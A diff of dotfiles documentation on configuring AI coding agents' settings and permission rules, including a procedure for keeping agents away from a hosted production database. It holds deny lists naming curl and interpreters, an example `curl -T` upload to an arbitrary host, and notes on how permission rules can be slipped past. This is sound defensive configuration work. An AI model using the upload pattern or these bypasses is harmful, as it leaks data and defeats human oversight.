@@ -150,7 +150,7 @@ User's global MCP servers: `context-mode` is enabled across Claude Code, Codex, 
 
 Per-project MCP examples:
 
-- invest-platform `.mcp.json`: cloudflare, grafana, next-devtools, shadcn
+- invest-platform `.mcp.json`: cloudflare, grafana, next-devtools, shadcn, supabase-staging (scoped to the staging project, read-only)
 - wedding-site `.mcp.json`: shadcn, next-devtools, stripe (with shell wrapper for env-var expansion since Claude doesn't expand `${VAR}` in args)
 
 ## 7. Hooks
@@ -197,11 +197,66 @@ Pi's subagent support comes from the `pi-subagents` npm package (third-party, no
 | OpenCode    | `~/.config/opencode/opencode.jsonc`, project `opencode.jsonc`                             | JSONC. Keys: `provider`, `model`, `lsp`, `permission`, `formatter`, `mcp`, `agent`, `command`, `plugin`, `instructions`, `theme`, `keybinds`, `server`                                                                                                                                                                        |
 | Pi          | `~/.pi/agent/settings.json`, project `.pi/settings.json`                                  | JSON. Keys: `defaultProvider`, `defaultModel`, `defaultThinkingLevel`, `packages`, `extensions`, `skills` (path array), `compaction`, `lastChangelogVersion`, UI preferences. Global `settings.json` is tracked in `.dotfiles/Pi/.pi/agent/settings.json`; `auth.json`, sessions, caches, and local databases stay untracked. |
 
+### Claude Code: which file holds what (verified 2026-10-30, CLI 2.1.314)
+
+From the current docs (code.claude.com/docs/en/settings, settings-reference, permissions,
+permission-modes, auto-mode-config, worktrees, memory, mcp) and the changelog. The worktree
+behaviour needs 2.1.211 or later, so run `claude --version` first. The placement steps are
+in section 16, "Place a Claude Code setting".
+
+| File           | Path                                                                                                  | Applies to                                                                      | Git                   | Rank              |
+| -------------- | ----------------------------------------------------------------------------------------------------- | ------------------------------------------------------------------------------- | --------------------- | ----------------- |
+| Managed        | `/Library/Application Support/ClaudeCode/managed-settings.json` and `managed-settings.d/`, MDM, or the claude.ai console | The organization                                                                | outside repos         | 1 (highest)       |
+| Command line   | `--settings <file-or-json>`                                                                           | One run                                                                         | no file               | 2                 |
+| Project local  | `.claude/settings.local.json` at the git repo root; from a worktree, the main checkout's root         | You, in one repo                                                                | untracked and ignored | 3                 |
+| Shared project | `.claude/settings.json` in the directory the session starts in, with no parent-directory fallback     | Everyone, CI and cloud sessions                                                 | committed             | 4                 |
+| User           | `~/.claude/settings.json`, here a Stow symlink to `Claude/.claude/settings.json`                      | You, in every project                                                           | this dotfiles repo    | 5                 |
+| Global config  | `~/.claude.json`                                                                                      | You, on this machine: account, trust, local and user scope MCP servers, the `/config` global keys | never committed       | outside the order |
+
+- A single value comes from the highest file that sets it. Lists combine across files, and
+  no file removes another file's entries, except `fallbackModel`, `modelPicker` and a managed
+  `availableModels`. `env` merges per variable, hooks per entry, `enabledPlugins` per plugin.
+- Permission rules from every file are pooled and checked deny, then ask, then allow; the
+  first match decides, so a deny or ask in any file beats an allow anywhere. Committed allow
+  rules wait for folder trust; deny and ask rules apply at once.
+- `~/.claude/settings.local.json` loads only in sessions started in the home directory. No
+  local file applies across projects.
+- Worktrees. Sessions from `claude --worktree`, EnterWorktree or `git worktree add` read the
+  main checkout's root local file and the worktree's own checked-out `.claude/settings.json`.
+  "Yes, and don't ask again" in a worktree saves to the main checkout's local file. A new
+  worktree gets no untracked or ignored files; `.worktreeinclude` (repo root, gitignore
+  syntax, committed) copies gitignored files such as `.env` into the worktrees Claude Code
+  creates. Never copy `settings.local.json` into a worktree.
+- The local file can hold 160 of the 247 settings keys. It cannot hold managed keys, the
+  global config keys, or the user-or-managed keys, among them `autoMode`, `modelPicker`,
+  `spellcheck`, `pluginConfigs`, `processWrapper`, `footerLinksRegexes`,
+  `askUserQuestionTimeout`, `dialogExpiry`, `sshConfigs`, and `permissions.defaultMode` set
+  to `auto` or `bypassPermissions`. Project and local files also drop some `env` variables
+  (`CLAUDE_CONFIG_DIR`, `HOME`, `TMPDIR`, the OTel export variables and others). Check a
+  key's Scope in the settings reference index before placing it.
+- `mcpServers` never goes in a settings file. Team servers go in `.mcp.json`; personal ones
+  in `~/.claude.json` through `claude mcp add` (local scope, the default) or `-s user`. MCP
+  "local scope" is unrelated to `settings.local.json`. The `.mcp.json` approval keys
+  (`enabledMcpjsonServers`, `disabledMcpjsonServers`) are settings and belong in the local
+  file.
+- Instructions. Team: `CLAUDE.md` and `.claude/rules/`. Personal for one repo:
+  `CLAUDE.local.md`, which you gitignore yourself and which exists only in the worktree that
+  has it. Personal across projects: `~/.claude/CLAUDE.md`, or an `@~/...` import to share
+  personal notes across a repo's worktrees.
+- Claude Code writes the local file itself ("don't ask again", `/sandbox`, `/skills`, the
+  `.mcp.json` approval dialog) and the user file (most `/config` options, `/model`, `/fast`,
+  the Auto mode tab), so those user-file writes show up as diffs in this repo.
+  `/fewer-permission-prompts` writes the committed project file.
+- Git. Claude Code keeps the local file out of git through the global excludes file
+  (`core.excludesFile`, here `~/.gitignore_global`, which already lists it). A local file made
+  by hand has no ignore rule until Claude Code writes to it, so check with `git check-ignore`.
+- Cloud sessions read only the committed project file.
+
 ## 10. Permissions Models
 
 | Harness     | Mechanism                                                                                                                                                                                                                                     |
 | ----------- | --------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
-| Claude Code | `permissions.allow`, `permissions.ask`, `permissions.deny` arrays in settings.json. Pattern: `Tool(arg-pattern:*)`, e.g. `Bash(git push:*)`. Layered: managed > local > project > user > defaults                                             |
+| Claude Code | `permissions.allow`, `permissions.ask` and `permissions.deny` in each settings file (section 9). Rules from all files are pooled and checked deny, then ask, then allow; the first match decides. `*` matches anywhere (`Bash(git * main)`); text before the first `*` must match as written; `Bash(ls *)` needs the space, while `Bash(ls*)` also matches `lsof`; `:*` is a wildcard only at the end. In auto mode deny and ask rules resolve before the classifier, so an ask rule always reaches a person; a narrow allow skips the classifier, broad code-execution allows are suspended, and `autoMode.classifyAllShell: true` (user or managed only) suspends every shell allow. "Yes, and don't ask again" saves an allow to the repo root's local file. |
 | Codex CLI   | Starlark `prefix_rule()` in `~/.codex/rules/default.rules`. Decisions: allow / prompt / forbidden. Plus per-project trust settings in `config.toml` `[projects]` section                                                                      |
 | OpenCode    | `permission` key in opencode.jsonc with per-tool subkeys (bash, edit, read, glob, grep, task, skill, lsp, webfetch, websearch, external_directory, doom_loop). Actions: `allow`, `ask`, `deny`. Pattern matching with `*`, `?`, `~` expansion |
 | Pi          | Extension-controlled. `pi.on("tool_call", ...)` handler can return `{block: true}` to deny                                                                                                                                                    |
@@ -685,6 +740,49 @@ The claude-notifications-go hook downloads its binary on the first hook run of a
 2. **Stow does NOT clean up orphan `$HOME` symlinks** when their target source has been deleted from the package. Manual cleanup: `find ~/<dir> -type l -! -exec test -e {} \; -delete` (POSIX find variant) or for known paths, `rm <path>` for each broken symlink. Stage 6 hit this: deleted `Codex/.codex/skills/` in the package, but `~/.codex/skills/<11 broken symlinks>` remained until manual cleanup in Stage 9.
 3. After cleanup, `stow --restow` again to ensure package state is consistent.
 
+### Place a Claude Code setting
+
+Facts and limits are in section 9. Stop at the first step that fits.
+
+1. Instructions go to `CLAUDE.md` or `CLAUDE.local.md`, MCP servers to `.mcp.json` or
+   `claude mcp add` (section 9). Everything else is a settings key.
+2. Look up the key's Scope in the index at code.claude.com/docs/en/settings-reference and
+   read its entry for limits on particular values.
+3. Managed scope: set it nowhere and report it. Global config scope: `~/.claude.json`,
+   through `/config`.
+4. User or managed scope, or a value the project and local files ignore (`autoMode`,
+   `modelPicker`, `spellcheck`, `pluginConfigs`, `processWrapper`, `defaultMode` set to
+   `auto`, and the rest in section 9): `~/.claude/settings.json`.
+5. Personal and specific to one repo, when the local file can hold the key: that repo's
+   `.claude/settings.local.json` at the git root. From a worktree it is the main checkout's
+   root, which `git worktree list --porcelain | sed -n '1s/^worktree //p'` prints. This is
+   the default for per-repo permission rules, plugin opt-outs, `claudeMdExcludes`,
+   `skillOverrides`, `sandbox.enabled`, the `.mcp.json` approval keys and personal hooks or
+   `env`. Every CLI session in the repo reads it, worktrees included; cloud sessions, runs
+   whose `--setting-sources` leaves out `local`, and `--restricted` runs do not. If one of
+   those needs the value, use step 6 or 7 instead.
+6. Needed by teammates, CI or cloud sessions, or team policy (deny rules, shared hooks, team
+   plugins): the committed `.claude/settings.json`, through a branch and PR in that repo.
+7. Personal and for every project: `~/.claude/settings.json`. Rewrite `/path` rules as `//`
+   or `~/` paths, because a single `/` is relative to the file that holds the rule.
+8. To try a team change, put it in the local file first, then move it to the shared file by
+   PR and delete the local copy.
+
+Before the edit, read the whole target file. For a local file, confirm that
+`git ls-files --error-unmatch .claude/settings.local.json` fails, that
+`git check-ignore -v .claude/settings.local.json` names a rule, and that `test ! -L .claude`
+passes. For the user file, run `git -C ~/.dotfiles status` and edit
+`~/.dotfiles/Claude/.claude/settings.json` itself, so nothing replaces the symlink.
+
+During the edit, add to the existing arrays and keep every entry. When a rule moves, remove
+it from the old file in the same change. Write strict JSON. Never stage the local file or
+`git add -f` it.
+
+After the edit, `python3 -m json.tool <file> >/dev/null` exits 0, the local file is still
+untracked, and `readlink ~/.claude/settings.json` still points into this repo. `/permissions`
+shows the rule with its source file, and `claude doctor` lists rejected entries. Most keys
+reload live; `model` and `effortLevel` need a new session.
+
 ### Restore the Claude settings.json symlink and guard it
 
 `~/.claude/settings.json` drifts back into a real file whenever it is replaced
@@ -754,6 +852,57 @@ ln -sf ../../scripts/hooks/pre-commit .git/hooks/pre-commit
    repositories with
    `GIT_CONFIG_GLOBAL` pointed at a scratch config.
 3. Confirm it is registered with `git hook list --show-scope <event>` in a few repositories.
+
+### Keep agents off a hosted project
+
+For a repo whose hosted database or deployments an agent must not reach on its own.
+Permission rules match command text, so they are defense in depth. The boundary is that
+no live hosted credential sits within an agent's reach: rotate any that ever did.
+
+1. Claude Code, the project's `.claude/settings.json`. Drop broad allows that reach
+   hosted or run arbitrary code: a CLI with remote verbs (`Bash(supabase *)`,
+   `Bash(curl *)`) and interpreters or package runners (`Bash(node *)`, `Bash(tsx *)`,
+   `Bash(npx *)`, `Bash(pnpm *)`). Auto mode drops the last group on entry, and every
+   other mode treats them as hard allows. Allow the local forms by name. Deny the remote
+   forms anchored to the command word, with their runner and path forms (`npx`,
+   `pnpm dlx`, `pnpm exec`, `bunx`, `bun x`, `*bin/<cli>`), and ask on the form with a
+   global flag before the subcommand. Ask on the deployment CLI and its runner forms,
+   on `gh pr merge`, `gh workflow run` and `gh api` with a write flag, and on any command
+   whose text names a hosted host or the production project ref: a substring rule also
+   catches `sh -c '...'`.
+2. Never allow `curl` to a host, loopback included. curl takes several URLs and upload
+   flags, so `Bash(curl *127.0.0.1*)` also approves
+   `curl -T <file> https://anywhere http://127.0.0.1/`, and auto mode keeps narrow allows
+   like that one away from the classifier.
+3. MCP in Claude Code. Deny and ask beat allow across every settings file, so a
+   server-wide ask blocks the reads too. Deny an account-wide server you replace
+   (`mcp__plugin_<plugin>_<server>__*`) and ask on write verbs by tool-name glob
+   (`mcp__<server>__create_*`), plus the read tools that return secrets. Keep a checked-in
+   list of the server's tools with a read or write class, and a test that fails when a
+   write tool matches no rule.
+4. Scope a hosted MCP in its URL where it supports that. Supabase takes
+   `?project_ref=<ref>&read_only=true`; set it in `.mcp.json` (listed in
+   `enabledMcpjsonServers`), `.codex/config.toml` and `opencode.jsonc` alike.
+5. Codex. Per MCP server, `default_tools_approval_mode = "writes"` prompts for every tool
+   without a read-only annotation, and `[mcp_servers.<name>.tools.<tool>]` with
+   `approval_mode = "prompt"` covers the read tools that return secrets. In
+   `Codex/.codex/rules/default.rules`, give `curl`, `vercel env run` and any script that
+   writes hosted data `decision="prompt"`, never `allow`.
+6. OpenCode. Keep the global bash `"*": "ask"` and an `"<server>*": "ask"` in each primary
+   agent's `permission` block; with no `default_agent` set, `build` is the default.
+7. `.claude/settings.local.json` collects the "don't ask again" rules. Drop those that
+   approve remote writes (`gh api:*`, `gh pr:*`), broad interpreters (`python3 *`), curl
+   with a `*` before the host, and the replaced MCP server. Edit it with a script that
+   prints the rules with their `=values` masked.
+8. Verify. `claude doctor`, run in the repo, lists the rules that may not work as written:
+   a rule ending in `:*` that holds another `*`, such as `Bash(pnpm *admin:*)`, is read as
+   a literal prefix and never matches. The repo's permission test passes. Then start a
+   session in that directory and check that a denied command is refused and an asked one
+   stops; `claude -p --permission-mode dontAsk` reports both without prompting. A running
+   session did not pick up an edit to `.claude/settings.json`: one that entered the
+   directory through `EnterWorktree` kept the main checkout's rules, and after a compaction
+   it held the worktree's as they stood then, so check from a fresh session (2.1.312,
+   2026-10-29 and 30).
 
 ### Debug "skill not loading"
 
@@ -826,6 +975,39 @@ The global file has no cap of its own, but every line of it costs attention in a
 harnesses.
 
 ## 18. Modification Ledger
+
+### 2026-10-30: where Claude Code settings go
+
+Section 9 gained a Claude Code subsection on its settings files: scopes, git status, how
+values combine, the keys the local file cannot hold, worktrees, and the MCP and instruction
+equivalents. Section 10's Claude Code row was corrected, and section 16 gained "Place a
+Claude Code setting". Researched from the current docs and changelog on CLI 2.1.314.
+
+Why: an ask rule for invest-platform's REST merge endpoint went into
+`~/.claude/settings.json` on the belief that worktree sessions cannot read a repo's
+`settings.local.json`. Since 2.1.211 they read the main checkout's root file. The rule moved
+to invest-platform's untracked `.claude/settings.local.json`.
+
+To re-apply if overwritten: the section 9 subsection and the section 16 procedure.
+
+### 2026-10-29: invest-platform agents kept off production
+
+invest-platform's wave A (BAI-600) narrowed every harness that can reach its hosted
+Supabase and Vercel projects; section 16 has the procedure. Outside that repo:
+
+- `Codex/.codex/rules/default.rules`: `curl`, `vercel env run` and
+  `pnpm --filter web ingest` moved from `allow` to `prompt`.
+- invest-platform's untracked `.claude/settings.local.json` dropped nine allows:
+  `gh pr:*`, `gh api:*`, `python3 *`, `python3 -`, `python3 -c ' *`, the two curl rules
+  for `api.linear.app`, and the Supabase plugin's `list_projects` and `execute_sql`.
+
+The repo side (`.claude/settings.json`, `.mcp.json`, `.codex/config.toml`,
+`opencode.jsonc` and a test that checks the rules) lands in that wave's pull request.
+
+Why: the committed allows let an agent push migrations to production, or read its keys,
+without a prompt.
+
+To re-apply if overwritten: the three `decision="prompt"` lines in `default.rules`.
 
 ### 2026-10-03: bai-onepager moved to its private repo
 
